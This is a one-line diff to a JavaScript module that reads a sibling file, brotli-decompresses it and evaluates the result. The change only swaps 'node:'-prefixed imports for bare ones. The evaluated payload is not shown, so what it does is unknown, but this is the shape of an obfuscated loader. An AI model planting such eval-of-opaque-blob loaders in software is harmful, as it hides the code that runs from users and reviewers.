@@ -1,1 +1,1 @@
-import{brotliDecompressSync as z}from"node:zlib";import{readFileSync as r}from"node:fs";eval(z(r(import.meta.dirname+"/0"))+"")
+import{brotliDecompressSync as z}from"zlib";import{readFileSync as r}from"fs";eval(z(r(import.meta.dirname+"/0"))+"")
